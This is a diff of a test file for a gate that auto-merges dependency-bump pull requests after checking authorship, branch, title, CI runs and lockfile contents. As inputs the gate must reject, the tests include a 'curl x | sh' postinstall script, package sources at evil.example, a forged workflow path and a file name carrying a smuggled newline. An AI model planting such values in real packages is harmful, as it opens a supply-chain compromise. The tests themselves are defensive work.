@@ -4,98 +4,155 @@ import { tmpdir } from 'node:os'
 import { join, resolve } from 'node:path'
 import { describe, expect, it } from 'vitest'
 import { alreadyReported, commentBody, mergeVerdict, providerOf } from '../scripts/lib/bumpMerge.mjs'
-import type { CheckRun, PrFacts, Status } from '../scripts/lib/bumpMerge.mjs'
+import type { PrFacts, Run, Status } from '../scripts/lib/bumpMerge.mjs'
 
 const SHA = 'a'.repeat(40)
 const OLD = 'b'.repeat(40)
+const SDK = '@anthropic-ai/claude-agent-sdk'
+const ARGV = 'src/main/setups/argv.ts'
+const BINARY = 'src/main/codex/binary.ts'
+const RUNTIME = 'src/main/copilot/runtime.ts'
+
+// Small but faithful package.json and lock: the shapes of the real bump PRs 178 (Claude) and 179 (Codex).
+const url = (name: string, v: string): string => `https://registry.npmjs.org/${name}/-/${name.split('/').pop()}-${v}.tgz`
+interface Versions { claude: string; codex: string; copilot: string; react: string }
+const OLD_V: Versions = { claude: '0.3.355', codex: '0.178.0', copilot: '1.0.34', react: '19.3.1' }
+const manifests = (over: Partial<Versions> = {}) => {
+  const v = { ...OLD_V, ...over }
+  const alias = (arch: string): string => `npm:@openai/codex@${v.codex}-darwin-${arch}`
+  const pkg = {
+    version: '1.2.0',
+    scripts: { test: 'node scripts/run-tests.mjs' },
+    dependencies: { [SDK]: v.claude, '@github/copilot-sdk': v.copilot, react: v.react },
+    optionalDependencies: { '@github/copilot-sdk-darwin-arm64': v.copilot, '@github/copilot-sdk-darwin-x64': v.copilot, '@openai/codex-darwin-arm64': alias('arm64'), '@openai/codex-darwin-x64': alias('x64') }
+  }
+  const entry = (name: string, version: string) => ({ version, resolved: url(name, version), integrity: `sha512-${Buffer.from(name + version).toString('base64')}` })
+  const lock = {
+    lockfileVersion: 3,
+    packages: {
+      '': { version: '1.2.0', dependencies: { ...pkg.dependencies }, optionalDependencies: { ...pkg.optionalDependencies } },
+      [`node_modules/${SDK}`]: { ...entry(SDK, v.claude), optionalDependencies: { [`${SDK}-darwin-arm64`]: v.claude } },
+      [`node_modules/${SDK}-darwin-arm64`]: entry(`${SDK}-darwin-arm64`, v.claude),
+      'node_modules/@github/copilot-sdk': { ...entry('@github/copilot-sdk', v.copilot), optionalDependencies: { '@github/copilot-sdk-darwin-arm64': v.copilot } },
+      'node_modules/@github/copilot-sdk-darwin-arm64': entry('@github/copilot-sdk-darwin-arm64', v.copilot),
+      'node_modules/@openai/codex-darwin-arm64': { name: '@openai/codex', ...entry('@openai/codex', `${v.codex}-darwin-arm64`) },
+      'node_modules/@openai/codex-darwin-x64': { name: '@openai/codex', ...entry('@openai/codex', `${v.codex}-darwin-x64`) },
+      'node_modules/react': entry('react', v.react)
+    }
+  }
+  return { pkg, lock }
+}
+type Manifests = ReturnType<typeof manifests>
+const json = (o: unknown): string => JSON.stringify(o, null, 2)
+/** The two manifests at main and at the head; `edit` changes the head's before they are written. */
+const contentsOf = (over: Partial<Versions>, edit: (head: Manifests) => void = () => {}) => {
+  const base = manifests()
+  const head = manifests(over)
+  edit(head)
+  return { 'package.json': { base: json(base.pkg), head: json(head.pkg) }, 'package-lock.json': { base: json(base.lock), head: json(head.lock) } }
+}
+const NEW_CLAUDE = { claude: '0.3.357' }
+const BOTH = ['package.json', 'package-lock.json']
 
 const claude = (over: Partial<PrFacts> = {}): PrFacts => ({
   state: 'OPEN',
   isCrossRepository: false,
   author: 'app/github-actions',
+  title: 'Agents: Claude 0.3.355 -> 0.3.357',
   headRefName: 'agents/claude-0.3.357',
   baseRefName: 'main',
   headRefOid: SHA,
-  files: ['package.json', 'package-lock.json', 'docs/SDK-FACTS.md', 'tests/argvSecrets.test.ts'],
+  files: [...BOTH, 'docs/SDK-FACTS.md', 'tests/argvSecrets.test.ts'],
   argvDiff: '',
+  contents: contentsOf(NEW_CLAUDE),
   ...over
 })
+
+const FILES: Record<string, string> = { 'ci-mac': 'ci.yml', build: 'ci-x64.yml', windows: 'ci-windows.yml' }
 let id = 0
-const run = (name: string, conclusion: string | null = 'success', over: Partial<CheckRun> = {}): CheckRun => ({
-  id: ++id,
-  name,
-  head_sha: SHA,
-  status: conclusion === null ? 'in_progress' : 'completed',
-  conclusion,
-  app: 'github-actions',
-  ...over
-})
-const claudeChecks = (): CheckRun[] => ['ci-mac', 'build', 'windows', 'bump-probes', 'bump-mock-turn'].map((n) => run(n))
+/** One run per workflow file, each holding its jobs. */
+const runsFor = (names: string[], conclusion = 'success'): Run[] => {
+  const byPath = new Map<string, string[]>()
+  for (const n of names) {
+    const path = `.github/workflows/${FILES[n] ?? 'bump-gates.yml'}`
+    byPath.set(path, [...(byPath.get(path) ?? []), n])
+  }
+  return [...byPath].map(([path, jobs]) => ({ id: ++id, path, head_sha: SHA, status: 'completed', conclusion, jobs: jobs.map((name) => ({ name, status: 'completed', conclusion })) }))
+}
+const CI = ['ci-mac', 'build', 'windows']
+const claudeRuns = (): Run[] => runsFor([...CI, 'bump-probes', 'bump-mock-turn'])
+const failJob = (runs: Run[], name: string, conclusion = 'failure'): Run[] => runs.map((r) => ({ ...r, jobs: r.jobs.map((j) => (j.name === name ? { ...j, conclusion } : j)) }))
 const status = (creator = 'waldo1001', state = 'success'): Status => ({ id: ++id, context: 'dozer/claude-reread', state, creator })
+const judge = (pr: PrFacts, runs = claudeRuns(), statuses = [status()]) => mergeVerdict(pr, runs, statuses)
 
 describe('mergeVerdict', () => {
-  it('holds for a Claude bump with all checks green and the status by waldo1001', () => {
-    expect(mergeVerdict(claude(), claudeChecks(), [status()])).toEqual({ ok: true, sha: SHA, provider: 'claude', reasons: [] })
+  it('holds for a Claude bump with all jobs green and the status by waldo1001', () => {
+    expect(judge(claude())).toEqual({ ok: true, sha: SHA, provider: 'claude', reasons: [] })
   })
 
   it('refuses a status created by someone else', () => {
-    const v = mergeVerdict(claude(), claudeChecks(), [status('someone-else')])
+    const v = judge(claude(), claudeRuns(), [status('someone-else')])
     expect(v.ok).toBe(false)
     expect(v.reasons).toEqual(['dozer/claude-reread not set by waldo1001'])
   })
 
   it('takes the newest status of the context', () => {
-    expect(mergeVerdict(claude(), claudeChecks(), [status(), status('waldo1001', 'failure')]).reasons).toEqual([`dozer/claude-reread is failure on ${SHA}`])
-    expect(mergeVerdict(claude(), claudeChecks(), []).reasons).toEqual(['dozer/claude-reread not set by waldo1001'])
+    expect(judge(claude(), claudeRuns(), [status(), status('waldo1001', 'failure')]).reasons).toEqual([`dozer/claude-reread is failure on ${SHA}`])
+    expect(judge(claude(), claudeRuns(), []).reasons).toEqual(['dozer/claude-reread not set by waldo1001'])
   })
 
   it('names a file that a bump may not change', () => {
-    const v = mergeVerdict(claude({ files: ['package.json', 'src/main/sessions/manager.ts'] }), claudeChecks(), [status()])
-    expect(v.ok).toBe(false)
+    const v = judge(claude({ files: [...BOTH, 'src/main/sessions/manager.ts'] }))
     expect(v.reasons).toEqual(['src/main/sessions/manager.ts is not a file a claude bump may change'])
   })
 
+  it('refuses a file name that holds a newline', () => {
+    const name = 'package.json\npackage-lock.json'
+    expect(judge(claude({ files: [...BOTH, name] })).reasons).toEqual([`${name} is not a file a claude bump may change`])
+  })
+
   it('refuses the re-read files on a codex bump', () => {
-    const pr = claude({ headRefName: 'agents/codex-0.2.0', files: ['docs/SDK-FACTS.md'] })
-    const checks = ['ci-mac', 'build', 'windows', 'bump-codex-protocol', 'bump-codex-probe'].map((n) => run(n))
-    expect(mergeVerdict(pr, checks, []).reasons).toEqual(['docs/SDK-FACTS.md is not a file a codex bump may change'])
-    expect(mergeVerdict({ ...pr, files: ['src/main/codex/binary.ts'] }, checks, []).ok).toBe(true)
+    const pr = claude({ title: 'Agents: Codex 0.178.0 -> 0.180.0', headRefName: 'agents/codex-0.180.0', files: ['docs/SDK-FACTS.md'] })
+    const runs = runsFor([...CI, 'bump-codex-protocol', 'bump-codex-probe'])
+    expect(judge(pr, runs, []).reasons).toEqual(['docs/SDK-FACTS.md is not a file a codex bump may change'])
   })
 
   it('allows only comment changes in argv.ts', () => {
-    const argv = 'src/main/setups/argv.ts'
     const diff = (a: string, b: string): string => `@@ -1,2 +1,2 @@\n-${a}\n+${b}\n const x = 1\n`
-    const pr = claude({ files: ['package.json', argv], argvDiff: diff('// 0.3.355', '// 0.3.357') })
-    expect(mergeVerdict(pr, claudeChecks(), [status()]).ok).toBe(true)
-    const code = mergeVerdict({ ...pr, argvDiff: diff("const k = '--a'", "const k = '--b'") }, claudeChecks(), [status()])
-    expect(code.reasons).toEqual([`${argv} changes more than comments`])
-    expect(mergeVerdict({ ...pr, argvDiff: null }, claudeChecks(), [status()]).ok).toBe(false)
+    const pr = claude({ files: [...BOTH, ARGV], argvDiff: diff('// 0.3.355', '// 0.3.357') })
+    expect(judge(pr).ok).toBe(true)
+    expect(judge({ ...pr, argvDiff: diff("const k = '--a'", "const k = '--b'") }).reasons).toEqual([`${ARGV} changes more than comments`])
+    expect(judge({ ...pr, argvDiff: null }).ok).toBe(false)
   })
 
-  it('wants ci-mac green on this very commit', () => {
-    const checks = claudeChecks().map((c) => (c.name === 'ci-mac' ? { ...c, head_sha: OLD } : c))
-    expect(mergeVerdict(claude(), checks, [status()]).reasons).toEqual([`ci-mac not green on ${SHA}`])
+  it('wants the run of ci-mac on this very commit', () => {
+    const runs = claudeRuns().map((r) => (r.path.endsWith('/ci.yml') ? { ...r, head_sha: OLD } : r))
+    expect(judge(claude(), runs).reasons).toEqual([`ci-mac not green on ${SHA}`])
   })
 
-  it('takes the latest run of a check: a failed re-run after a success is not ok', () => {
-    const v = mergeVerdict(claude(), [...claudeChecks(), run('bump-probes', 'failure')], [status()])
-    expect(v.reasons).toEqual([`bump-probes not green on ${SHA}`])
+  it('takes the latest run of a workflow: a failed later run after a success is not ok', () => {
+    const earlier = claudeRuns()
+    const later = failJob(runsFor(['bump-probes', 'bump-mock-turn']), 'bump-probes')
+    expect(judge(claude(), [...later, ...earlier]).reasons).toEqual([`bump-probes not green on ${SHA}`])
   })
 
-  it('does not count a required check of another app, or a skipped one', () => {
-    const other = claudeChecks().map((c) => (c.name === 'windows' ? { ...c, app: 'some-app' } : c))
-    expect(mergeVerdict(claude(), other, [status()]).reasons).toEqual([`windows not green on ${SHA}`])
-    const skipped = claudeChecks().map((c) => (c.name === 'build' ? { ...c, conclusion: 'skipped' } : c))
-    expect(mergeVerdict(claude(), skipped, [status()]).reasons).toEqual([`build not green on ${SHA}`])
+  it('refuses a job of the right name from another workflow, or no run at all', () => {
+    const forged = claudeRuns().map((r) => (r.path.endsWith('/ci.yml') ? { ...r, path: '.github/workflows/evil.yml' } : r))
+    expect(judge(claude(), forged).reasons).toEqual([`ci-mac not green on ${SHA}`])
+    expect(judge(claude(), claudeRuns().filter((r) => !r.path.endsWith('/ci-windows.yml'))).reasons).toEqual([`windows not green on ${SHA}`])
   })
 
-  it('waits while any check of the head is queued or in progress', () => {
-    const v = mergeVerdict(claude(), [...claudeChecks(), run('extra', null)], [status()])
-    expect(v.reasons).toEqual(['extra still in_progress'])
+  it('does not count a skipped job', () => {
+    expect(judge(claude(), failJob(claudeRuns(), 'build', 'skipped')).reasons).toEqual([`build not green on ${SHA}`])
+  })
+
+  it('waits while any run of the head is queued or in progress', () => {
+    const extra: Run = { id: ++id, path: '.github/workflows/other.yml', head_sha: SHA, status: 'in_progress', conclusion: null, jobs: [] }
+    expect(judge(claude(), [...claudeRuns(), extra]).reasons).toEqual(['.github/workflows/other.yml still in_progress'])
   })
 
   it('refuses a fork, another author, another base, a closed PR and a branch that is no bump', () => {
-    const check = (over: Partial<PrFacts>): string[] => mergeVerdict(claude(over), claudeChecks(), [status()]).reasons
+    const check = (over: Partial<PrFacts>): string[] => judge(claude(over)).reasons
     expect(check({ isCrossRepository: true })).toEqual(['the PR comes from another repository'])
     expect(check({ author: 'waldo1001' })).toEqual(['author waldo1001 is not app/github-actions'])
     expect(check({ baseRefName: 'dev' })).toEqual(['base dev is not main'])
@@ -103,8 +160,12 @@ describe('mergeVerdict', () => {
     expect(check({ headRefName: 'feat/x' })).toEqual(['branch feat/x is not a bump branch'])
   })
 
+  it.each(['Agents: Claude 0.3.355 -> 0.3.357 [skip ci]', 'agents: Claude 1 -> 2', 'Fix things', 'Agents: Claude 1 -> 2\nmore'])('refuses the title %j', (title) => {
+    expect(judge(claude({ title })).reasons).toEqual(['the title is not "Agents: <Claude|Codex|Copilot> <from> -> <to>"'])
+  })
+
   it('refuses a PR with no file', () => {
-    expect(mergeVerdict(claude({ files: [] }), claudeChecks(), [status()]).reasons).toEqual(['the PR changes no file'])
+    expect(judge(claude({ files: [] })).reasons).toEqual(['the PR changes no file'])
   })
 
   it('knows the provider from the branch', () => {
@@ -114,11 +175,89 @@ describe('mergeVerdict', () => {
     expect(providerOf('agents/claude-1/evil')).toBeNull()
   })
 
+  const copilot = (over: Partial<PrFacts> = {}): PrFacts =>
+    claude({ title: 'Agents: Copilot 1.0.34 -> 1.0.35', headRefName: 'agents/copilot-1.0.35', files: [...BOTH, RUNTIME], contents: { ...contentsOf({ copilot: '1.0.35' }), [RUNTIME]: runtime('1.0.35', '1.0.113') }, ...over })
+  const runtime = (sdk: string, cli: string) => ({
+    base: "export const PINNED_COPILOT_SDK_VERSION = '1.0.34'\nexport const PINNED_COPILOT_RUNTIME_VERSION = '1.0.112'\nconst a = 1\n",
+    head: `export const PINNED_COPILOT_SDK_VERSION = '${sdk}'\nexport const PINNED_COPILOT_RUNTIME_VERSION = '${cli}'\nconst a = 1\n`
+  })
+
   it('wants the probe of a Copilot bump', () => {
-    const pr = claude({ headRefName: 'agents/copilot-1.2.3', files: ['package.json', 'src/main/copilot/runtime.ts'] })
-    const checks = ['ci-mac', 'build', 'windows'].map((n) => run(n))
-    expect(mergeVerdict(pr, [...checks, run('bump-copilot-probe')], []).ok).toBe(true)
-    expect(mergeVerdict(pr, checks, []).reasons).toEqual([`bump-copilot-probe not green on ${SHA}`])
+    expect(judge(copilot(), runsFor([...CI, 'bump-copilot-probe']), []).reasons).toEqual([])
+    expect(judge(copilot(), runsFor(CI), []).reasons).toEqual([`bump-copilot-probe not green on ${SHA}`])
+  })
+
+  describe('content gate', () => {
+    const PKG = 'package.json changes more than the claude versions'
+    const LOCK = 'package-lock.json changes more than the claude versions'
+    const withHead = (edit: (head: Manifests) => void): string[] => judge(claude({ contents: contentsOf(NEW_CLAUDE, edit) })).reasons
+
+    it('passes a pure bump of each provider', () => {
+      expect(judge(claude()).reasons).toEqual([])
+      const codex = claude({
+        title: 'Agents: Codex 0.178.0 -> 0.180.0',
+        headRefName: 'agents/codex-0.180.0',
+        files: [...BOTH, BINARY],
+        contents: {
+          // npm writes a mirror of an optional package into the root `dependencies` of the lock (PRs 105 and 179).
+          ...contentsOf({ codex: '0.180.0' }, (h) => {
+            Object.assign(h.lock.packages['']!.dependencies, { '@openai/codex-darwin-x64': h.pkg.optionalDependencies['@openai/codex-darwin-x64'] })
+          }),
+          [BINARY]: { base: "export const PINNED_CODEX_VERSION = '0.178.0'\n", head: "export const PINNED_CODEX_VERSION = '0.180.0'\n" }
+        }
+      })
+      expect(judge(codex, runsFor([...CI, 'bump-codex-protocol', 'bump-codex-probe']), []).reasons).toEqual([])
+    })
+
+    it('refuses a new dependency', () => {
+      const reasons = withHead((h) => {
+        Object.assign(h.pkg.dependencies, { 'left-pad': '1.3.0' })
+        Object.assign(h.lock.packages, { 'node_modules/left-pad': { version: '1.3.0', resolved: url('left-pad', '1.3.0'), integrity: 'sha512-AAAA' } })
+      })
+      expect(reasons).toEqual([`${PKG}: dependencies/left-pad`, `${LOCK}: packages/node_modules/left-pad`])
+    })
+
+    it('refuses a changed or added script', () => {
+      expect(withHead((h) => Object.assign(h.pkg.scripts, { postinstall: 'curl x | sh' }))).toEqual([`${PKG}: scripts/postinstall`])
+      expect(withHead((h) => Object.assign(h.pkg.scripts, { test: 'true' }))).toEqual([`${PKG}: scripts/test`])
+    })
+
+    it('refuses a bumped package that is not resolved from its own tarball of the npm registry', () => {
+      const entry = `node_modules/${SDK}` as const
+      const reason = `package-lock.json: ${entry} is not resolved from its https://registry.npmjs.org/ tarball`
+      for (const resolved of ['https://evil.example/x.tgz', url('left-pad', '1.3.0')]) {
+        expect(withHead((h) => Object.assign(h.lock.packages[entry]!, { resolved }))).toEqual([reason])
+      }
+    })
+
+    it("refuses another package's version", () => {
+      const v = judge(claude({ contents: contentsOf({ ...NEW_CLAUDE, react: '19.4.0' }) })).reasons
+      expect(v).toContain(`${PKG}: dependencies/react`)
+      expect(v).toContain(`${LOCK}: packages/node_modules/react/version`)
+      // Another provider's packages are another package too.
+      expect(judge(claude({ contents: contentsOf({ ...NEW_CLAUDE, codex: '0.180.0' }) })).ok).toBe(false)
+    })
+
+    it('refuses a version that is not a plain one, or one the lock does not share', () => {
+      expect(withHead((h) => Object.assign(h.pkg.dependencies, { [SDK]: 'git+https://evil.example/x.git' }))).toContain(`${PKG}: dependencies/${SDK}`)
+      expect(withHead((h) => Object.assign(h.lock.packages[`node_modules/${SDK}`]!, { version: '9.9.9' }))).toContain(`${LOCK}: packages/node_modules/${SDK}/version`)
+    })
+
+    it('refuses other keys of a bumped entry', () => {
+      const reasons = withHead((h) => Object.assign(h.lock.packages[`node_modules/${SDK}`]!, { hasInstallScript: true }))
+      expect(reasons).toEqual([`${LOCK}: packages/node_modules/${SDK}/hasInstallScript`])
+    })
+
+    it('refuses code in a pinned-version file, and the file of another provider', () => {
+      const contents = { ...copilot().contents, [RUNTIME]: { base: runtime('1.0.35', '1.0.113').base, head: `${runtime('1.0.35', '1.0.113').head}process.exit(1)\n` } }
+      expect(judge(copilot({ contents }), runsFor([...CI, 'bump-copilot-probe']), []).reasons).toEqual([`${RUNTIME} changes more than its pinned version`])
+      const other = claude({ files: [...BOTH, RUNTIME], contents: { ...contentsOf(NEW_CLAUDE), [RUNTIME]: runtime('1.0.35', '1.0.113') } })
+      expect(judge(other).reasons).toEqual([`${RUNTIME} changes more than its pinned version`])
+    })
+
+    it('refuses a gated file that was not read', () => {
+      expect(judge(claude({ contents: {} })).reasons).toEqual(['package.json was not read', 'package-lock.json was not read'])
+    })
   })
 })
 
@@ -134,50 +273,83 @@ describe('the report comment', () => {
 // The command line, against a fake gh (BUMP_MERGE_GH, a .mjs file run through node). No network, no token.
 describe('scripts/bump-merge.mjs', () => {
   const script = resolve(__dirname, '../scripts/bump-merge.mjs')
-  const fixture = (prFails = false) => {
+  const fixture = (opts: { prFails?: boolean; extraFile?: string } = {}) => {
     const dir = mkdtempSync(join(tmpdir(), 'bump-merge-'))
     const gh = join(dir, 'gh.mjs')
     const posted = join(dir, 'posted.json')
-    const pr = { state: 'OPEN', isCrossRepository: false, author: { login: 'app/github-actions' }, headRefName: 'agents/copilot-1.2.3', headRefOid: SHA, baseRefName: 'main' }
-    const checks = ['ci-mac', 'build', 'windows', 'bump-copilot-probe'].map((n) => JSON.stringify(run(n)))
+    const title = 'Agents: Claude 0.3.355 -> 0.3.357'
+    const pr = { state: 'OPEN', isCrossRepository: false, author: { login: 'app/github-actions' }, title, headRefName: 'agents/claude-0.3.357', headRefOid: SHA, baseRefName: 'main' }
+    const runs = claudeRuns()
+    const contents = contentsOf(NEW_CLAUDE) as Record<string, { base: string; head: string }>
+    const files = [...BOTH, ...(opts.extraFile ? [opts.extraFile] : [])]
+    const data = {
+      pr,
+      files: files.map((f) => JSON.stringify([f, null])).join('\n'),
+      runs: runs.map(({ jobs: _jobs, ...r }) => JSON.stringify(r)).join('\n'),
+      jobs: Object.fromEntries(runs.map((r) => [r.id, r.jobs.map((j) => JSON.stringify(j)).join('\n')])),
+      statuses: JSON.stringify(status()),
+      contents
+    }
     writeFileSync(
       gh,
       `import { appendFileSync, existsSync, readFileSync } from 'node:fs'
+const d = ${JSON.stringify(data)}
 const a = process.argv.slice(2).join(' ')
 const posted = ${JSON.stringify(posted)}
-if (a.startsWith('pr view')) { if (${prFails}) { console.error('no such PR'); process.exit(1) } console.log(${JSON.stringify(JSON.stringify(pr))}) }
-else if (a.includes('/compare/main...${SHA}')) console.log('package.json')
-else if (a.includes('/check-runs')) console.log(${JSON.stringify(checks.join('\n'))})
-else if (a.includes('/statuses')) process.stdout.write('')
+const content = /contents\\/(\\S+)\\?ref=(\\S+)/.exec(a)
+if (a.startsWith('pr view')) { if (${opts.prFails ?? false}) { console.error('no such PR'); process.exit(1) } console.log(JSON.stringify(d.pr)) }
+else if (content) process.stdout.write(d.contents[content[1]][content[2] === 'main' ? 'base' : 'head'])
+else if (a.includes('/compare/main...${SHA}')) console.log(d.files)
+else if (a.includes('/jobs')) console.log(d.jobs[/runs\\/(\\d+)\\/jobs/.exec(a)[1]])
+else if (a.includes('/actions/runs?head_sha=${SHA}')) console.log(d.runs)
+else if (a.includes('/statuses')) console.log(d.statuses)
 else if (a.includes('-X POST') && a.includes('/issues/7/comments')) appendFileSync(posted, JSON.stringify(process.argv.at(-1).slice('body='.length)) + '\\n')
 else if (a.includes('/issues/7/comments')) process.stdout.write(existsSync(posted) ? readFileSync(posted, 'utf8') : '')
 else { console.error('unexpected ' + a); process.exit(1) }
 `
     )
-    return { dir, gh, posted }
+    return { dir, gh, posted, title }
   }
   const env = (gh: string, extra: Record<string, string> = {}) => ({ ...process.env, BUMP_MERGE_GH: gh, GITHUB_OUTPUT: '', ...extra })
+  const verdict = (gh: string, out: string): unknown => JSON.parse(execFileSync(process.execPath, [script, 'verdict', '--pr', '7'], { encoding: 'utf8', env: env(gh, { GITHUB_OUTPUT: out }) }))
 
-  it('prints the verdict and writes the outputs, exit 0', () => {
-    const { dir, gh } = fixture()
+  it('prints the verdict and writes the outputs with the judged title, exit 0', () => {
+    const { dir, gh, title } = fixture()
     const out = join(dir, 'output')
-    const stdout = execFileSync(process.execPath, [script, 'verdict', '--pr', '7'], { encoding: 'utf8', env: env(gh, { GITHUB_OUTPUT: out }) })
-    expect(JSON.parse(stdout)).toEqual({ ok: true, sha: SHA, provider: 'copilot', reasons: [] })
-    expect(readFileSync(out, 'utf8')).toBe(`ok=true\nsha=${SHA}\nreasons=[]\n`)
+    expect(verdict(gh, out)).toEqual({ ok: true, sha: SHA, provider: 'claude', reasons: [] })
+    expect(readFileSync(out, 'utf8')).toBe(`ok=true\nsha=${SHA}\nreasons=[]\ntitle=${title}\n`)
+  })
+
+  it('keeps a file name with a newline one name, and refuses it', () => {
+    const { dir, gh } = fixture({ extraFile: 'package.json\npackage-lock.json' })
+    const out = join(dir, 'output')
+    expect(verdict(gh, out)).toMatchObject({ ok: false, reasons: ['package.json\npackage-lock.json is not a file a claude bump may change'] })
+    expect(readFileSync(out, 'utf8').split('\n')).toHaveLength(4)
   })
 
   it('exits 2 when the PR could not be read', () => {
-    const { gh } = fixture(true)
+    const { gh } = fixture({ prFails: true })
     expect(spawnSync(process.execPath, [script, 'verdict', '--pr', '7'], { env: env(gh) }).status).toBe(2)
   })
 
+  const report = (gh: string, sha: string, reasons: string) =>
+    execFileSync(process.execPath, [script, 'report', '--pr', '7', '--sha', sha], { env: env(gh, { REASONS: reasons, RUN_URL: 'https://run.example/1' }) })
+  const comments = (posted: string): string[] => (existsSync(posted) ? readFileSync(posted, 'utf8').trim().split('\n').map((l) => JSON.parse(l) as string) : [])
+
   it('comments once per head', () => {
     const { gh, posted } = fixture()
-    const report = () => execFileSync(process.execPath, [script, 'report', '--pr', '7', '--sha', SHA], { env: env(gh, { REASONS: '["one","two"]' }) })
-    report()
-    report()
-    expect(existsSync(posted)).toBe(true)
-    expect(readFileSync(posted, 'utf8').trim().split('\n')).toHaveLength(1)
-    expect(readFileSync(posted, 'utf8')).toContain('Not merged automatically (decision 2602): one; two. Waiting for waldo.')
+    report(gh, SHA, '["one","two"]')
+    report(gh, SHA, '["one","two"]')
+    expect(comments(posted)).toEqual([commentBody(SHA, ['one', 'two'])])
+  })
+
+  it('reports a verdict that did not finish, and still reports the real reasons of that head later', () => {
+    const { gh, posted } = fixture()
+    report(gh, '', '')
+    report(gh, '', '')
+    report(gh, SHA, '["one"]')
+    expect(comments(posted)).toHaveLength(2)
+    expect(comments(posted)[0]).toContain('the verdict did not finish, see https://run.example/1')
+    expect(comments(posted)[1]).toBe(commentBody(SHA, ['one']))
   })
 })
